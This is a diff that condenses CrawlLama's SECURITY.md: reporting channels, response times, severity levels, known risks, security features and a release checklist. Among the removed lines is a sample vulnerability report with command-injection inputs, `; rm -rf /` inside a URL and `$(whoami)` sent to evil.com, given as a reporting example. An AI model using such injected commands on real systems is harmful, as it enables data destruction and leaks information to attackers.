@@ -1,445 +1,191 @@
 # Security Policy
 
-> **Status:** Current | **Version:** v1.4.12 | **Last Updated:** 2026-12-04 | **Last Reviewed:** 2026-12-04
-
----
+> **Status:** Current | **Version:** v1.4.12 | **Last Updated:** 2027-01-01 | **Last Reviewed:** 2027-01-01
 
 **Navigation:** [README](README.md) | [Contributing](CONTRIBUTING.md) | [Docs](docs/README.md) | [Changelog](CHANGELOG.md)
 
 ---
 
-## Security Policy
-
-The security of CrawlLama is important to us. If you discover a vulnerability, please report it responsibly.
-
 ## Supported Versions
 
-We provide security updates for the following versions:
-
-| Version    | Supported          |
-|------------|--------------------|
-| **1.4.12** | :white_check_mark: |
-| 1.4.11     | :x:                |
-| 1.3.x      | :x:                |
-| 1.2.x      | :x:                |
-| < 1.2      | :x:                |
+| Version | Security updates |
+|---------|------------------|
+| **1.4.12** | Yes |
+| 1.4.11 and older | No |
 
 ## Reporting Vulnerabilities
 
-### Please DO NOT report publicly
+**Do not open a public GitHub issue for a vulnerability.** That could put other users at risk. Report it through one of these channels:
 
-**Do NOT create public GitHub Issues for vulnerabilities.** This could put other users at risk.
+- **GitHub Security Advisory (preferred):** open [Security Advisories](https://github.com/arn-c0de/Crawllama/security/advisories), click "Report a vulnerability" and fill out the form.
+- **Email (alternative for sensitive leaks):** [arn-c0de@protonmail.com](mailto:arn-c0de@protonmail.com), subject `[SECURITY] Short Description`. Proton Mail offers end-to-end encryption.
 
-### Responsible Disclosure
+Please include:
 
-Please report vulnerabilities responsibly via:
-
-#### GitHub Security Advisory (preferred)
-
-1. Go to [Security Advisories](https://github.com/arn-c0de/Crawllama/security/advisories)
-2. Click "Report a vulnerability"
-3. Fill out the form with details
-
-#### Email (alternative for sensitive leaks)
-
-- **Email**: [arn-c0de@protonmail.com](mailto:arn-c0de@protonmail.com)
-- **Subject**: `[SECURITY] Short Description`
-- **Encryption**: Proton Mail offers end-to-end encryption
-
-### What should the report include?
-
-Please provide as many details as possible:
-
-- **Type of vulnerability** (e.g. Code Injection, XSS, Arbitrary File Read)
-- **Affected version(s)**
-- **Steps to reproduce**
-- **Proof of Concept (PoC)** code or screenshot
-- **Potential impact** (e.g. RCE, data leak, DoS)
-- **Suggested solution** (optional)
-- **CVE-ID** (if already available)
-
-**Example:**
-
-~~~markdown
-**Vulnerability:** Command Injection in page_reader.py
-
-**Version:** v1.3.0
-
-**Description:**
-The function `fetch_page()` in `tools/page_reader.py` does not properly validate user input, which can lead to command injection.
-
-**Steps:**
-1. Start CrawlLama
-2. Enter the following URL: `http://example.com; rm -rf /`
-3. Command is executed on the system
-
-**Impact:**
-Remote Code Execution (RCE) as the user running CrawlLama
-
-**PoC:**
-```python
-from tools.page_reader import fetch_page
-fetch_page("http://evil.com$(whoami)")
-```
-
-**Suggestion:**
-URL validation with `validators.url()` before processing
-~~~
-
----
+- Type of vulnerability (e.g. code injection, XSS, arbitrary file read)
+- Affected version(s) and component (file or endpoint)
+- Steps to reproduce, with proof-of-concept code or a screenshot
+- Potential impact (e.g. remote code execution, data leak, denial of service)
+- Suggested solution and CVE ID, if you have them
 
 ### Response Times
 
-We strive for the following response times:
+We aim for:
 
-- **Initial response**: Within 48 hours
-- **First assessment**: Within 7 days
-- **Fix for critical issues**: Within 30 days
-- **Fix for moderate issues**: Within 90 days
+| Step | Target |
+|------|--------|
+| Initial response | 48 hours |
+| First assessment | 7 days |
+| Fix for critical issues | 30 days |
+| Fix for moderate issues | 90 days |
 
-## Severity Levels
+### Severity Levels
 
-We use the [CVSS v3.1](https://www.first.org/cvss/calculator/3.1) scoring system:
+Severity follows [CVSS v3.1](https://www.first.org/cvss/calculator/3.1):
 
-| Severity     | CVSS Score | Examples                     |
-|--------------|------------|------------------------------|
-| **Critical** | 9.0–10.0   | RCE, Authentication Bypass   |
-| **High**     | 7.0–8.9    | SQL Injection, XSS           |
-| **Medium**   | 4.0–6.9    | CSRF, Information Disclosure |
-| **Low**      | 0.1–3.9    | Minor Information Leaks      |
+| Severity | CVSS score | Examples |
+|----------|------------|----------|
+| **Critical** | 9.0–10.0 | Remote code execution, authentication bypass |
+| **High** | 7.0–8.9 | SQL injection, XSS |
+| **Medium** | 4.0–6.9 | CSRF, information disclosure |
+| **Low** | 0.1–3.9 | Minor information leaks |
+
+### Disclosure Policy
+
+After a vulnerability is fixed:
+
+1. A security advisory is published on GitHub.
+2. A CVE is requested for high and critical issues.
+3. The release notes mention the fix without details.
+4. The reporter is credited, if desired.
+5. Full disclosure follows after a 30-day waiting period.
+
+There is no bug bounty program. Reporters are credited in the release notes and in the hall of fame, if desired.
+
+**Hall of fame:** no reports yet.
 
 ## Known Security Risks
 
-### Local Operation Required
+### Local Operation
 
-CrawlLama is designed for **local operation**. All LLM processing (Ollama) happens locally, ensuring data privacy. However, web searches and data fetching inherently require internet access and are not local operations. For enhanced privacy during these operations, you can enable the built-in **[Tor Mode](docs/guides/TOR_MODE.md)** (`TOR_MODE=1`) or use a VPN/proxy.
+CrawlLama is designed for **local operation**, and with Ollama all LLM processing stays on your machine. Cloud providers (OpenAI, Anthropic, Groq) receive your prompts if you configure them. Web searches and page fetches always need internet access; use [Tor Mode](docs/guides/TOR_MODE.md) (`TOR_MODE=1`), a VPN or a proxy for more privacy.
 
-If exposed publicly (e.g. via FastAPI):
+The API binds to `127.0.0.1` by default. If you expose it, follow [Production Deployment](#production-deployment).
 
- **Important Security Measures:**
+### Web Scraping
 
-1. **Authentication**: Implement API key authentication
-2. **Rate Limiting**: Use the built-in per-endpoint API rate limiting (set `RATE_LIMIT_SECRET` in `.env`)
-3. **Input Validation**: All user inputs are validated
-4. **Firewall**: Expose API only via firewall/reverse proxy
-5. **HTTPS**: Use TLS for encrypted communication
+Websites may contain harmful content, user-controlled URLs can be abused for server-side request forgery (SSRF), and redirects or large downloads can exhaust resources. Mitigations:
 
-### Web Scraping Risks
-
-- **Malicious Content**: Websites may contain harmful content
-- **SSRF**: Server-Side Request Forgery via user-controlled URLs
-- **DoS**: Infinite redirects or large downloads
-
-**Mitigation:**
-- Domain blacklist enabled (`data/blacklist.txt`)
-- Timeout limits configured
-- Max response size limited
+- SSRF validation with DNS-rebinding protection, repeated for every redirect (`utils/validators.py`, `utils/safe_fetch.py`)
+- Domain blacklist (`data/blacklist.txt`)
+- Timeouts, redirect limits and response size limits
 - robots.txt is respected
 
 ### LLM-specific Risks
 
-- **Prompt Injection**: Malicious prompts in search results
-- **Data Poisoning**: False information in RAG database
-- **Model Hallucination**: Generated misinformation
+Search results can contain prompt injections, the RAG database can contain false information, and the model can hallucinate. Mitigations:
 
-**Mitigation:**
-- Optional hallucination detection (`core/hallu/`, facade `core/hallu_detect.py`; disabled by default in `config.json.example` for performance)
-- Output sanitization and `[EXTERNAL_WEB_CONTENT_*]` trust markers
+- Injection filtering and `[EXTERNAL_WEB_CONTENT_*]` trust markers around crawled pages. This reduces the risk but does not remove it: a hostile page can still influence the text of an answer (see finding 4 of the [security audit](docs/SECURITY_AUDIT_2026-07-23.md)).
+- Optional [hallucination detection](docs/guides/HALLUCINATION_DETECTION.md), disabled by default for performance
 - Source attribution
 
 ### Dependency Vulnerabilities
 
-We monitor dependencies regularly:
-
 ```bash
-# Check dependencies
+# Check dependencies for known vulnerabilities
 pip-audit
 safety check
 
-# Check the lockfile and installed package requirements
+# Check the lockfile and the installed packages
 uv lock --check
 uv run --no-sync python scripts/check_installed.py
 
-# Check the review list against pyproject.toml
+# Check the review list against pyproject.toml (omit --check to refresh it)
 python scripts/check_packages.py --check --output config/packages_to_check.txt
-
-# Refresh the review list after editing dependencies
-python scripts/check_packages.py --output config/packages_to_check.txt
 ```
 
-Use `uv >= 0.9.8` and `uv sync` with your usual extras to remove vulnerable
-`orjson` installations (#168–#170). LangSmith and LangGraph SDK now use
-`meteorjson` directly. ChromaDB still requires `orjson` by name, so we use the
-[compatibility extra](https://pypi.org/project/meteorjson/#migrating-from-orjson).
-The installed dependency check runs `uv pip check` and accepts that single
-missing requirement only after verifying that ChromaDB loads `meteorjson`
-and that the upstream `orjson` distribution is absent.
+Dependabot creates pull requests for security updates.
 
-Revisit the replacement before [Trail of Bits' maintenance commitment](https://blog.trailofbits.com/2026/12/10/unpatched-critical-vulnerabilities-in-orjson/)
+**`orjson` replacement:** use `uv >= 0.9.8` and run `uv sync` with your usual extras to remove vulnerable
+`orjson` installations (#168–#170). LangSmith and LangGraph SDK use `meteorjson` directly. ChromaDB still
+requires `orjson` by name, so we use the
+[compatibility extra](https://pypi.org/project/meteorjson/#migrating-from-orjson). `check_installed.py` runs
+`uv pip check` and accepts that single missing requirement only after verifying that ChromaDB loads
+`meteorjson` and that the upstream `orjson` distribution is absent. Revisit the replacement before
+[Trail of Bits' maintenance commitment](https://blog.trailofbits.com/2026/12/10/unpatched-critical-vulnerabilities-in-orjson/)
 ends on May 31, 2027.
-
-**Automatic updates:** Dependabot is enabled and creates PRs for security updates.
 
 ## Security Features
 
-CrawlLama has the following built-in security features:
+The [API Security Hardening Guide](docs/security/api-security-guide.md) describes the API features in detail, including endpoints and examples.
 
-### 1. Authentication & Authorization
+| Feature | Summary |
+|---------|---------|
+| Authentication | `X-API-Key` header; failed attempts are limited per IP (`AUTH_FAILURE_LIMIT`, default 20 per minute) |
+| Roles (RBAC) | `admin` (everything), `user` (queries, memory, sessions), `read_only` (queries and read endpoints; default for new principals) |
+| CSRF protection | Token from `POST /csrf-token` in the `X-CSRF-Token` header for the protected write endpoints, plus Origin/Referer validation |
+| Rate limiting | `RATE_LIMIT` (default 60 requests per minute) per principal; stricter per-endpoint limits when Redis is available |
+| Sessions and memory | Each API principal has its own conversation session and memory store |
+| Audit log | `logs/audit.json`, owner-only, readable through `GET /admin/audit/logs` (admin) |
+| API key rotation | Several active keys per user, expiry and revocation through `/admin/api-keys/*` |
+| Security headers | Content-Security-Policy, `X-Content-Type-Options`, `X-Frame-Options: DENY`, `X-XSS-Protection`, `Referrer-Policy`, `Permissions-Policy`; `Strict-Transport-Security` over HTTPS |
+| Startup validation | Refuses insecure settings, warns about incomplete ones; `SECURITY_STRICT_MODE=true` also blocks on a short API key |
+| Input validation | `is_safe_url()`, `validate_url_ssrf_safe()`, `validate_query()`, `sanitize_llm_output()` (importable from `utils/validators.py`) |
+| Domain blacklist | `data/blacklist.txt`, one regular expression per line |
+| Plugin verification | A plugin runs only if `config.json` lists it with `enabled: true` and a matching SHA-256; the hash is checked on the exact bytes executed, and plugin names are validated against path traversal |
+| Encrypted keys | `SecureConfig().set_api_key("NAME", "secret", encrypt=True)` (`utils/secure_config.py`) stores a key encrypted in `.env`; without `encrypt=True` it is stored as plain text |
 
-```python
-# API Key Authentication
-X-API-Key: your-secure-api-key-here
-
-# Role-Based Access Control (RBAC)
-# - admin: Full access to all endpoints
-# - user: Standard access (queries, memory, sessions)
-# - read_only: Read-only access (queries only)
-```
-
-### 2. CSRF Protection
-
-```python
-# Cross-Site Request Forgery protection
-# Required for all state-changing operations (POST/PUT/PATCH/DELETE)
-
-# 1. Get CSRF token
-POST /csrf-token
-Headers: X-API-Key: your-key
-
-# 2. Use token in subsequent requests
-PATCH /config
-Headers:
- X-API-Key: your-admin-key
- X-CSRF-Token: token-from-step-1
-```
-
-### 3. Input Validation
-
-```python
-# utils/validators.py
-is_safe_url() # Check URL format / SSRF safety
-validate_query() # Check query length/content
-sanitize_llm_output() # Clean LLM output
-validate_url_ssrf_safe() # SSRF protection with DNS rebinding detection
-```
-
-### 4. Rate Limiting
-
-```python
-# Distributed rate limiting with Redis
-# Falls back to in-memory if Redis unavailable
-# Per-user, per-endpoint limits
-
-# Default: 60 requests/minute
-# Configurable via RATE_LIMIT environment variable
-```
-
-### 5. Per-Principal Session Management
-
-```python
-# Isolated per-principal conversation sessions (api/sessions.py)
-# Clients cannot view or continue another principal's session state
-POST /session/save   # Persist current session state (user role + CSRF)
-POST /session/load   # Reload persisted session state (user role + CSRF)
-POST /session/clear  # Reset conversation history (user role + CSRF)
-```
-
-### 6. Audit Logging
-
-```python
-# Comprehensive security event logging
-# - All API requests logged
-# - Authentication/authorization events
-# - Configuration changes
-# - Security events (CSRF, rate limits)
-
-# Query audit logs (admin only):
-GET /admin/audit/logs?event_type=authentication&status=failure
-```
-
-### 7. API Key Rotation
-
-```python
-# Graceful key rotation with zero downtime
-# Multiple active keys per user
-
-# Generate new key:
-POST /admin/api-keys/generate
-
-# Rotate existing key:
-POST /admin/api-keys/rotate
-
-# List your keys:
-GET /admin/api-keys/list
-
-# Revoke old key:
-DELETE /admin/api-keys/revoke/{key_id}
-```
-
-### 8. Domain Blacklist
-
-```python
-# data/blacklist.txt
-# Blocks known malicious domains
-malware-site.com
-phishing-domain.net
-```
-
-### 9. Secure Config
-
-```python
-# API keys are stored encrypted
-from utils.secure_config import SecureConfig
-config = SecureConfig()
-config.set_api_key("api_key", "secret", encrypt=True) # Encrypted
-```
-
-### 10. Plugin Verification & Isolation
-
-```python
-# Plugins loaded via PluginManager (and POST /plugins/{name}/load) require:
-# - Explicit allowlist entry in config.json (enabled: true)
-# - Matching SHA-256 hash verified on the exact bytes executed
-# - Path traversal validation on plugin names
-```
-
-### 11. Security Headers
-
-All responses include comprehensive security headers:
-- `Content-Security-Policy`: Strict CSP to prevent XSS
-- `X-Content-Type-Options: nosniff`: Prevent MIME sniffing
-- `X-Frame-Options: DENY`: Prevent clickjacking
-- `X-XSS-Protection: 1; mode=block`: Legacy XSS protection
-- `Strict-Transport-Security`: Force HTTPS (when using HTTPS)
-- `Referrer-Policy: strict-origin-when-cross-origin`: Control referrer leakage
-
-### 12. Origin/Referer Validation
-
-CSRF protection includes Origin and Referer header validation for all state-changing requests.
-
-### 13. Startup Security Validation
-
-Automatic security configuration validation on startup:
-- Checks API key strength
-- Validates allowed hosts/origins configuration
-- Warns about insecure settings
-- Optional strict mode to block startup on security issues
-
-## Security Best Practices
+## Best Practices
 
 ### For Users
 
-1. **Do not commit secrets**: Use `.env` for API keys
-2. **Strong API keys**: Use keys with at least 32 characters
-3. **Configure production settings**:
- ```bash
- # .env
- CRAWLLAMA_API_KEY=your-strong-api-key-min-32-chars
- ALLOWED_HOSTS=yourdomain.com,www.yourdomain.com
- ALLOWED_ORIGINS=https://yourdomain.com,https://www.yourdomain.com
- RATE_LIMIT_SECRET=your-secret-for-rate-limiting
- HMAC_KEY=your-dedicated-hmac-key-for-pii-hashing
- SECURITY_STRICT_MODE=true
- REDIS_URL=redis://localhost:6379/0 # For distributed deployments
- ```
-4. **Do not expose API**: Local access only recommended, or use reverse proxy with TLS
-5. **Use RBAC**: Assign appropriate roles (admin/user/read_only) to API keys
-6. **Rotate API keys**: Regularly rotate keys using the rotation endpoint
-7. **Monitor audit logs**: Check `/admin/audit/logs` regularly for suspicious activity
-8. **Keep updated**: Install security updates promptly
-9. **Enable CSRF protection**: Always include CSRF tokens for state-changing operations
-10. **Review sessions**: Check active sessions and revoke suspicious ones
+- Keep secrets in `.env` and never commit them. Use API keys with at least 32 characters.
+- Keep the API local, or put it behind a reverse proxy with TLS.
+- Give each API key the lowest role it needs, and rotate keys regularly.
+- Install security updates promptly.
 
 ### For Developers
 
-1. **Validate input**: Use `validators.py` for all inputs
-2. **Sanitize output**: Clean LLM outputs before display
-3. **Keep secrets out of code**: Never in code, always in `.env`
-4. **Check dependencies**: Run `pip-audit` before every release
-5. **Write security tests**: Cover CSRF, RBAC, input validation, etc.
-6. **Use CSRF protection**: Apply `Depends(verify_csrf_token)` to state-changing endpoints
-7. **Apply RBAC**: Use `Depends(verify_role(Role.ADMIN))` for admin-only endpoints
-8. **Log security events**: Use `audit_logger` for security-relevant actions
-9. **Follow principle of least privilege**: Grant minimum necessary permissions
-10. **Code review**: Have security-critical changes reviewed
+- Validate inputs and sanitize LLM output with the helpers above.
+- Protect write endpoints with the guard sets in `api/dependencies.py` (`USER_WRITE`, `ADMIN_WRITE`, ...). They combine rate limit, `verify_csrf_token` and `verify_role(...)`.
+- Log security-relevant actions with the audit logger (`core/audit_logger.py`).
+- Write security tests (CSRF, RBAC, input validation) and have security-critical changes reviewed.
+- Run `pip-audit` before every release.
 
-### For Production Deployment
+### Production Deployment
 
-1. **Use HTTPS**: Always use TLS in production
-2. **Configure firewall**: Only expose necessary ports
-3. **Use Redis**: Enable Redis for distributed rate limiting and CSRF storage
-4. **Set strict mode**: Enable `SECURITY_STRICT_MODE=true` to block on security issues
-5. **Monitor logs**: Set up log aggregation (ELK, Splunk, etc.)
-6. **Backup API keys**: Store key backups securely
-7. **Document roles**: Keep record of who has which role
-8. **Regular audits**: Review audit logs weekly
-9. **Incident response plan**: Have a plan for security incidents
-10. **Update regularly**: Subscribe to security advisories
+```bash
+# .env
+CRAWLLAMA_API_KEY=                  # at least 32 characters
+RATE_LIMIT_SECRET=                  # persistent secret; the API does not start without it
+HMAC_KEY=                           # dedicated key for hashing personal data
+ALLOWED_HOSTS=yourdomain.com,www.yourdomain.com
+ALLOWED_ORIGINS=https://yourdomain.com,https://www.yourdomain.com
+SECURITY_STRICT_MODE=true
+REDIS_URL=redis://localhost:6379/0  # for distributed deployments
+```
+
+- Use HTTPS and expose only the necessary ports through a firewall or reverse proxy.
+- Never enable `CRAWLLAMA_DEV_MODE`.
+- Use Redis for shared rate limits, CSRF tokens, roles and API keys when several processes serve the API.
+- Review `/admin/audit/logs` weekly and set up log aggregation.
+- Store key backups securely and record who has which role.
+- Have an incident plan, see [Secret Leak Response](docs/security/SECRET_LEAK_RESPONSE.md), and subscribe to the security advisories.
 
 ## Security Checklist Before Release
 
-- [ ] `pip-audit` shows no critical/high vulnerabilities
-- [ ] No secrets committed in code/config (`uv run python scripts/secret_scanner.py`)
-- [ ] `.env.example` contains only placeholders
+- [ ] `pip-audit` shows no critical or high vulnerabilities
+- [ ] No secrets in code or config (`uv run python scripts/secret_scanner.py`), and `.env.example` contains only placeholders
+- [ ] Security tests pass (`uv run pytest tests/security/ -v`). They cover rate limiting (Redis and fallback), input validation, CSRF, RBAC and managed keys, key storage, session isolation, file permissions, and headers on `403`/`429`
+- [ ] New write endpoints have CSRF protection and a role check
+- [ ] LLM output is sanitized where it is displayed
 - [ ] Domain blacklist updated
-- [ ] Rate limiting enabled and tested (atomic Redis WATCH/MULTI + fallback)
-- [ ] Input validation for all user inputs
-- [ ] Output sanitization for LLM responses
-- [ ] CSRF protection applied to state-changing endpoints
-- [ ] RBAC roles configured and tested (including managed-key principal ownership)
-- [ ] Audit logging enabled and tested (`0o600` across rotations)
-- [ ] API key rotation mechanism tested
-- [ ] Per-principal session isolation verified (`tests/security/test_principal_sessions.py`)
-- [ ] Security headers validated (preserved on `403`/`429`)
-- [ ] Origin/Referer validation tested
-- [ ] Startup security validation passes (`SECURITY_STRICT_MODE=true`)
-- [ ] Security tests pass (`uv run pytest tests/security/ -v`)
+- [ ] Startup validation passes with `SECURITY_STRICT_MODE=true`
+- [ ] Production configuration reviewed (`ALLOWED_HOSTS`, `ALLOWED_ORIGINS`, `HMAC_KEY`, `RATE_LIMIT_SECRET`, Redis, TLS)
 - [ ] Documentation updated (`SECURITY.md`, `docs/security/api-security-guide.md`, `docs/guides/API_USAGE.md`)
-- [ ] Production configuration reviewed (`ALLOWED_HOSTS`, `ALLOWED_ORIGINS`, `HMAC_KEY`, `RATE_LIMIT_SECRET`)
-- [ ] Redis configured for distributed deployments
-- [ ] HTTPS/TLS configured for production
-
-## Disclosure Policy
-
-After fixing a vulnerability:
-
-1. **Security advisory** is published on GitHub
-2. **CVE** is requested (for high/critical)
-3. **Release notes** mention the fix (without details)
-4. **Credits** for the reporter (if desired)
-5. **30-day waiting period** before full disclosure
-
-## Hall of Fame
-
-We thank the following security researchers for responsible disclosure:
-
-<!-- 
-Example format:
-- **[Name]** - [Vulnerability Type] - [Month Year]
--->
-
-*No reports yet - be the first!*
-
-## Bug Bounty Program
-
-Currently, we have **no official bug bounty program**.
-
-However, we honor all security reports with:
-- **Public credits** (if desired)
-- **Mention in release notes**
-- **Hall of Fame entry**
-
-## Contact
-
-- **GitHub Security**: [Security Advisories](https://github.com/arn-c0de/Crawllama/security/advisories)
 
 ## Further Resources
 
 - [OWASP Top 10](https://owasp.org/www-project-top-ten/)
 - [CWE Top 25](https://cwe.mitre.org/top25/)
-- [CVSS Calculator](https://www.first.org/cvss/calculator/3.1)
-- [Responsible Disclosure Policy](https://en.wikipedia.org/wiki/Responsible_disclosure)
-
----
-
-**Thank you for helping keep CrawlLama secure!** 
+- [Responsible disclosure](https://en.wikipedia.org/wiki/Responsible_disclosure)
